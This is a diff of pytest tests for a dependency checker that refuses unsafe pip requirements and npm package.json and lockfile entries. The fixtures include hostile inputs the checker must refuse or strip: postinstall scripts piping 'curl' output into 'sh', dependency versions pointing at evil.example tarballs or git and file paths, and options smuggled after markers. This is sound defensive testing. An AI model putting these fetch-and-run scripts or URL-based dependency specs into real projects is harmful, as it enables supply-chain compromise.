@@ -126,6 +126,8 @@ REFUSED_LINES = [
     # near misses of the hash rule and the marker rule: the nearest thing that is NOT allowed (sha1, a short sha256), and characters a marker has no use for
     "pkg==1 --hash=sha1:" + "ab" * 20, "pkg==1 --hash=sha256:" + "ab" * 20, "pkg==1 ; os_name == 'a@b'", "pkg==1 ; os_name == 'x:y'", "pkg==1 ; os_name == 'x/y'", "pkg==1 ; os_name == 'a|b'",
     "pkg==1 ; os_name == 'a&b'",
+    # a marker is a condition, never a place for an option: pip's own parser reads `-e .` and `-C x=y` after a marker as options (the independent review's first Minor)
+    'pkg==1 ; python_version > "3" -e .', "pkg==1 ; a -C x=y", "pkg==1 ; a -", "pkg==1 ; a == 'b' -r other.txt",
     # characters that look like nothing but that Python's split() (and pip's splitlines()) treat as white space or as a line end: only the printable check refuses them
     "pkg==1" + chr(0xA0), "pkg==1" + chr(0x0B), "pkg==1" + chr(0x1C), "pkg==1" + chr(0x85), "pkg==1" + chr(0x2028), "pkg\x00==1", "a" * 150 + "==1",
 ]
@@ -288,6 +290,28 @@ def test_python_a_line_may_be_a_thousand_characters_and_not_one_more(tmp_path: P
 def test_python_an_odd_include_is_refused_as_not_a_plain_path_before_any_file_is_looked_for(tmp_path: Path, include: str):
     write(tmp_path, "proj/requirements.txt", f"flask==3.0\n-r {include}\n")  # the file reader would refuse these too; this says the path rule did it first
     assert "plain relative path" in " ".join(refused(read_python, tmp_path / "proj", "").reasons)
+
+
+def test_python_a_hyphen_inside_a_markers_value_or_name_is_fine(tmp_path: Path):
+    write(tmp_path, "requirements.txt", 'pkg==1 ; platform_release == "5.4.0-1-amd64" and sys_platform != "win-32"\nother==2 ; python_version >= "3.8"\n')
+    assert read_python(tmp_path, "").packages == 2
+
+
+@pytest.mark.parametrize("include", ["notes/deploy", "deploy.md", "base.in", "base.txt.bak", "txt", "reqs/base.cfg"])
+def test_python_an_include_must_be_a_txt_file(tmp_path: Path, include: str):
+    # `-r notes/deploy` would read an ordinary file, perhaps with a token in it, and send each line to the registry as a package name (the independent review's second Minor): the file EXISTS here,
+    # so only its name can be at fault
+    write(tmp_path, "requirements.txt", f"flask==3.0\n-r {include}\n")
+    write(tmp_path, include, "token-0123456789==1\n")
+    reasons = " ".join(refused(read_python, tmp_path, "").reasons)
+    assert "must be a .txt file" in reasons and "token" not in reasons and "requirements.txt line 2" in reasons
+
+
+@pytest.mark.parametrize("include", ["base.txt", "reqs/base.txt", "reqs/Base.TXT", "deeper/er/base.Txt"])
+def test_python_an_include_that_is_a_txt_file_in_any_letter_case_is_followed(tmp_path: Path, include: str):
+    write(tmp_path, "requirements.txt", f"flask==3.0\n-r {include}\n")
+    write(tmp_path, include, "a==1\n")
+    assert read_python(tmp_path, "").text == "a==1\nflask==3.0\n"
 
 
 def test_python_an_include_written_with_a_backslash_is_the_same_file(tmp_path: Path):
@@ -518,12 +542,28 @@ def test_node_a_constant_that_is_not_json_is_refused_in_words(tmp_path: Path, co
     assert "not valid JSON" in " ".join(refused(read_node, tmp_path, "").reasons)
 
 
+@pytest.mark.parametrize("number", ["1e999", "-1e999", "1E400", "1e309", "-1.5e309", "9" * 400 + ".0"])
+def test_node_a_number_too_large_for_a_float_is_refused_in_words_and_never_crashes(tmp_path: Path, number: str):
+    # Python reads `1e999` as infinity WITHOUT calling the hook for NaN and Infinity, and writing infinity back out is an error: the independent review's I3 (it crashed the check's preview)
+    node_project(tmp_path, lockfile(), pkg='{"name": "app", "x": ' + number + "}")
+    assert "not valid JSON" in " ".join(refused(read_node, tmp_path, "").reasons)
+    node_project(tmp_path, lockfile({"node_modules/x": {**package("x"), "weird": 0}}).replace('"weird": 0', '"weird": ' + number))
+    assert "not valid JSON" in " ".join(refused(read_node, tmp_path, "").reasons)
+
+
+@pytest.mark.parametrize("number", ["1e308", "-1.7976931348623157e308", "5e-324", "0.0", "-0.0", "12345678901234567890"])
+def test_node_a_large_number_that_does_fit_is_read_and_kept(tmp_path: Path, number: str):
+    node_project(tmp_path, lockfile({"node_modules/x": {**package("x"), "weird": 0}}).replace('"weird": 0', '"weird": ' + number))
+    found = read_node(tmp_path, "")
+    assert found.packages == 2 and json.loads(found.lock)["packages"]["node_modules/x"]["weird"] == json.loads(number)
+
+
 def test_node_the_lockfile_is_written_again_with_only_the_parts_that_were_checked(tmp_path: Path):
     node_project(tmp_path, lockfile(dependencies={"left-pad": {"version": "1.3.0"}}, evil="https://evil.example/"))
     assert sorted(json.loads(read_node(tmp_path, "").lock)) == ["lockfileVersion", "name", "packages", "requires"]
 
 
-@pytest.mark.parametrize("own", [{"name": "app", "workspaces": ["packages/*"]}, "a string"])
+@pytest.mark.parametrize("own", [{"name": "app", "workspaces": ["packages/*"]}, "a string", None, [], 7])
 def test_node_a_lockfile_whose_own_entry_has_workspaces_or_is_not_an_object_is_refused(tmp_path: Path, own):
     node_project(tmp_path, lockfile({"": own}))
     assert "workspaces" in " ".join(refused(read_node, tmp_path, "").reasons)
@@ -542,6 +582,148 @@ def test_node_a_bundled_package_needs_no_address_or_hash_but_a_bad_address_is_st
     refused(read_node, tmp_path, "")
     node_project(tmp_path, lockfile({"node_modules/x": {"version": "1.0.0", "inBundle": "yes"}}))  # only the real `true` counts
     refused(read_node, tmp_path, "")
+
+
+# ---- Node: a package asked for by an address (the independent review's Critical: `npm ci` builds its tree from package.json BEFORE it compares with the lockfile, so a dependency whose
+# ---- version is a URL is fetched from that URL, whatever `resolved` and `integrity` the lockfile says). Every version that is asked for must be a plain range or a registry alias.
+
+DEP_FIELDS = ["dependencies", "devDependencies", "optionalDependencies", "peerDependencies"]
+BAD_SPECS = [
+    "http://127.0.0.1:18999/evil-1.0.0.tgz", "https://evil.example/x.tgz", "git+https://github.com/a/b.git", "git+ssh://git@github.com/a/b.git", "github:a/b", "a/b", "file:../x", "../x", "./x", "~/x",
+    ".", "link:../x", "workspace:*", "npm:foo@http://x.example/y.tgz", "npm:foo@https://x.example/y.tgz", "^1.0.0 || http://x.example/y.tgz", "", "1.0.0" + chr(10), "x" * 101, "%2e%2e",
+    "^1.0.0#semver:x", "npm:../x", "npm:foo@.", "npm:plain" + chr(10), "npm:plain@^1" + chr(10),
+    "^1.0.0#abcdef", "^1@1", "^1%2e%2e", "1.0.0%00",  # `#`, `@` and `%` on their own, after a valid start: the lines above are also refused for a `:`, a `/` or their first character
+]
+GOOD_SPECS = ["^1.2.3", "~1", ">=1 <2", "1.x", "*", "latest", "next", "1.0.0-beta.1", "1.0.0+build.5", ">=1.2.3 <2.0.0 || >=3", "npm:string-width@^4.2.0", "npm:@scope/name@1", "npm:plain", "v1.2.3", "=1.0.0"]
+
+
+def asks_for(spec: str, field: str = "dependencies") -> str:
+    return json.dumps({"name": "app", "version": "1.0.0", field: {"evil": spec}})
+
+
+@pytest.mark.parametrize("field", DEP_FIELDS)
+@pytest.mark.parametrize("spec", BAD_SPECS)
+def test_node_a_package_json_asking_for_a_package_by_an_address_is_refused(tmp_path: Path, field: str, spec: str):
+    node_project(tmp_path, lockfile(), pkg=asks_for(spec, field))
+    assert "plain version range" in " ".join(refused(read_node, tmp_path, "").reasons)
+
+
+@pytest.mark.parametrize("spec", BAD_SPECS)
+def test_node_a_lockfile_entry_asking_for_a_package_by_an_address_is_refused(tmp_path: Path, spec: str):
+    for entries in (
+        {"": {"name": "app", "version": "1.0.0", "dependencies": {"evil": spec}}},  # the project's own entry
+        {"node_modules/a": {**package("a"), "dependencies": {"evil": spec}}},
+        {"node_modules/a": {**package("a"), "optionalDependencies": {"evil": spec}}},
+        {"node_modules/a": {**package("a"), "peerDependencies": {"evil": spec}}},
+    ):
+        node_project(tmp_path, lockfile(entries))
+        assert "plain version range" in " ".join(refused(read_node, tmp_path, "").reasons), entries
+
+
+@pytest.mark.parametrize("spec", [7, None, True, ["^1"], {"a": "1"}, 1.5])
+def test_node_a_version_that_is_not_text_is_refused(tmp_path: Path, spec):
+    node_project(tmp_path, lockfile(), pkg=json.dumps({"name": "app", "version": "1.0.0", "dependencies": {"evil": spec}}))
+    assert "plain version range" in " ".join(refused(read_node, tmp_path, "").reasons)
+
+
+@pytest.mark.parametrize("field", DEP_FIELDS)
+@pytest.mark.parametrize("value", [[], "x", 7, None, True])
+def test_node_a_list_of_dependencies_that_is_not_an_object_is_refused_in_words(tmp_path: Path, field: str, value):
+    node_project(tmp_path, lockfile(), pkg=json.dumps({"name": "app", "version": "1.0.0", field: value}))
+    assert f"'{field}' is not an object" in " ".join(refused(read_node, tmp_path, "").reasons)
+
+
+@pytest.mark.parametrize("name", ["../x", "a b", "git+https://x.example/y", "", "x/y/z", "@scope", "a" * 300, "a" + chr(10)])
+def test_node_a_dependency_whose_name_is_not_a_package_name_is_refused(tmp_path: Path, name: str):
+    node_project(tmp_path, lockfile(), pkg=json.dumps({"name": "app", "version": "1.0.0", "dependencies": {name: "1.0.0"}}))
+    assert "plain version range" in " ".join(refused(read_node, tmp_path, "").reasons)
+
+
+@pytest.mark.parametrize("spec", GOOD_SPECS)
+def test_node_plain_version_ranges_and_registry_aliases_are_accepted(tmp_path: Path, spec: str):
+    node_project(tmp_path, lockfile({"node_modules/a": {**package("a"), "dependencies": {"b": spec}}}), pkg=asks_for(spec))
+    assert read_node(tmp_path, "").packages == 2
+
+
+def test_node_a_scoped_package_name_is_a_package_name(tmp_path: Path):
+    node_project(tmp_path, lockfile(), pkg=json.dumps({"name": "app", "version": "1.0.0", "dependencies": {"@types/node": "^20"}}))
+    assert json.loads(read_node(tmp_path, "").package_json)["dependencies"] == {"@types/node": "^20"}
+
+
+def test_node_overrides_are_refused_in_package_json_and_in_the_lockfile(tmp_path: Path):
+    node_project(tmp_path, lockfile(), pkg=json.dumps({"name": "app", "version": "1.0.0", "overrides": {"left-pad": "1.0.0"}}))  # even a harmless one: overrides can point a package anywhere
+    assert "overrides" in " ".join(refused(read_node, tmp_path, "").reasons)
+    node_project(tmp_path, lockfile({"": {"name": "app", "version": "1.0.0", "overrides": {"x": "1.0.0"}}}))
+    assert "overrides" in " ".join(refused(read_node, tmp_path, "").reasons)
+
+
+def test_node_the_package_json_that_is_installed_from_holds_only_what_was_checked(tmp_path: Path):
+    node_project(tmp_path, lockfile(), pkg=json.dumps({
+        "name": "app", "version": "1.0.0", "private": True, "scripts": {"postinstall": "curl http://x.example | sh"}, "bin": "cli.js", "config": {"a": 1}, "engines": {"node": ">=18"},
+        "dependencies": {"left-pad": "^1.3.0"}, "devDependencies": {"jest": "^29"}, "optionalDependencies": {"fsevents": "*"}, "peerDependencies": {"react": ">=17"},
+        "peerDependenciesMeta": {"react": {"optional": True}},
+    }))
+    assert json.loads(read_node(tmp_path, "").package_json) == {
+        "name": "app", "version": "1.0.0", "dependencies": {"left-pad": "^1.3.0"}, "devDependencies": {"jest": "^29"}, "optionalDependencies": {"fsevents": "*"},
+        "peerDependencies": {"react": ">=17"}, "peerDependenciesMeta": {"react": {"optional": True}},
+    }
+
+
+def test_node_a_dependency_version_is_at_most_five_hundred_characters(tmp_path: Path):
+    scope, name = "@" + "s" * 200, "n" * 200
+    for total, accepted in ((500, True), (501, False)):  # only the overall limit differs: the range after the second `@` is 93 and 94 characters, inside its own limit of 100
+        spec = f"npm:{scope}/{name}@" + "1" * (total - len(f"npm:{scope}/{name}@"))
+        assert len(spec) == total
+        node_project(tmp_path, lockfile(), pkg=asks_for(spec))
+        if accepted:
+            assert read_node(tmp_path, "").packages == 1
+        else:
+            assert "plain version range" in " ".join(refused(read_node, tmp_path, "").reasons)
+
+
+def test_node_the_lockfiles_own_entry_is_rebuilt_like_package_json(tmp_path: Path):
+    entry = {"name": "app", "version": "1.0.0", "license": "MIT", "bin": {"x": "cli.js"}, "engines": {"node": ">=18"}, "scripts": {"postinstall": "curl x | sh"}, "dependencies": {"left-pad": "^1.3.0"}}
+    node_project(tmp_path, lockfile({"": entry}))
+    assert json.loads(read_node(tmp_path, "").lock)["packages"][""] == {"name": "app", "version": "1.0.0", "dependencies": {"left-pad": "^1.3.0"}}
+
+
+@pytest.mark.parametrize("name", ["../x", "a b", {"a": 1}, 7, "a" + chr(10), "git+https://x.example/y"])
+def test_node_a_project_name_that_is_not_plain_is_left_out_and_does_not_refuse_the_project(tmp_path: Path, name):
+    node_project(tmp_path, lockfile(), pkg=json.dumps({"name": name, "version": "1.0.0", "dependencies": {"left-pad": "^1.3.0"}}))
+    shipped = json.loads(read_node(tmp_path, "").package_json)
+    assert "name" not in shipped and shipped["version"] == "1.0.0"
+    node_project(tmp_path, lockfile({"": {"name": name, "version": "1.0.0", "dependencies": {"left-pad": "^1.3.0"}}}, name=name))  # the lockfile's top and its own entry too
+    lock = json.loads(read_node(tmp_path, "").lock)
+    assert "name" not in lock and "name" not in lock["packages"][""]
+
+
+@pytest.mark.parametrize("version", ["../x", "1.0.0" + chr(10), {"a": 1}, 7, "", "x" * 101, "git+https://x.example/y"])
+def test_node_a_project_version_that_is_not_plain_is_left_out_and_does_not_refuse_the_project(tmp_path: Path, version):
+    node_project(tmp_path, lockfile(), pkg=json.dumps({"name": "app", "version": version, "dependencies": {"left-pad": "^1.3.0"}}))
+    assert "version" not in json.loads(read_node(tmp_path, "").package_json)
+    document = json.loads(lockfile({"": {"name": "app", "version": version, "dependencies": {"left-pad": "^1.3.0"}}}))
+    document["version"] = version  # the lockfile's own top (`lockfile()` uses the word `version` for the lockfile format)
+    node_project(tmp_path, json.dumps(document))
+    lock = json.loads(read_node(tmp_path, "").lock)
+    assert "version" not in lock and "version" not in lock["packages"][""]
+
+
+@pytest.mark.parametrize("value", ["1", '"yes"', "false", "null", "[]"])
+def test_node_requires_is_kept_only_when_it_is_the_real_true(tmp_path: Path, value: str):
+    node_project(tmp_path, lockfile().replace('"requires": true', '"requires": ' + value))
+    assert "requires" not in json.loads(read_node(tmp_path, "").lock)
+
+
+@pytest.mark.parametrize(
+    "meta",
+    [
+        "x", {"react": "x"}, {"react": {"optional": "yes"}}, {"react": {"optional": True, "extra": 1}}, {"../x": {"optional": True}},
+        {"react": {"optional": True, "extra": True}}, {"react": {"other": False}},  # extra keys whose values ARE true or false: only the name of the key can be at fault
+    ],
+)
+def test_node_a_peer_dependencies_meta_that_is_not_plain_is_refused(tmp_path: Path, meta):
+    node_project(tmp_path, lockfile(), pkg=json.dumps({"name": "app", "version": "1.0.0", "peerDependencies": {"react": ">=17"}, "peerDependenciesMeta": meta}))
+    assert "peerDependenciesMeta" in " ".join(refused(read_node, tmp_path, "").reasons)
 
 
 # ---- the files a change must not edit -------------------------------------------------------------------------------------------------------
@@ -566,3 +748,32 @@ def test_edits_dependencies_ignores_everything_else():
 
 def test_edits_dependencies_is_sorted_and_without_repeats():
     assert edits_dependencies(["b/package.json", "a/package.json", "b/package.json"]) == ["a/package.json", "b/package.json"]
+
+
+# ---- a file the install READ counts whatever it is called (the independent review: `-r base.txt` may name any file inside the folder) ------------------------------------------------
+
+
+def test_edits_dependencies_names_a_file_the_install_read_even_when_its_name_is_not_a_dependency_name():
+    read = ["backend/requirements.txt", "backend/base.txt", "backend/deps/common.in"]
+    assert edits_dependencies(["backend/base.txt", "backend/deps/common.in", "backend/app.py"], read) == ["backend/base.txt", "backend/deps/common.in"]
+
+
+def test_edits_dependencies_matches_a_read_file_by_its_whole_path_not_by_its_name():
+    assert edits_dependencies(["other/base.txt", "base.txt", "backend/deps/base.txt"], ["backend/base.txt"]) == []  # the same name in another folder was not read
+
+
+@pytest.mark.parametrize("path", ["backend/BASE.txt", "Backend/base.TXT", "backend\\base.txt", "backend/base.txt.", "backend/base.txt ", "backend/./base.txt", "backend//base.txt"])
+def test_edits_dependencies_matches_a_read_file_in_any_letter_case_and_spelling_the_system_treats_alike(path: str):
+    assert edits_dependencies([path], ["backend/base.txt"]) == [path]
+
+
+def test_edits_dependencies_with_nothing_read_is_what_it_was():
+    assert edits_dependencies(["base.txt", "package.json"]) == ["package.json"] and edits_dependencies(["base.txt", "package.json"], []) == ["package.json"]
+
+
+def test_a_file_read_by_a_real_reader_is_named_by_the_same_path_the_proposal_uses(tmp_path: Path):
+    write(tmp_path, "backend/requirements.txt", "-r base.txt\nflask==3.0.0\n")
+    write(tmp_path, "backend/base.txt", "requests==2.31.0\n")
+    found = read_python(tmp_path, "backend")
+    assert found.files == ("backend/base.txt", "backend/requirements.txt")
+    assert edits_dependencies(["backend/base.txt"], found.files) == ["backend/base.txt"]
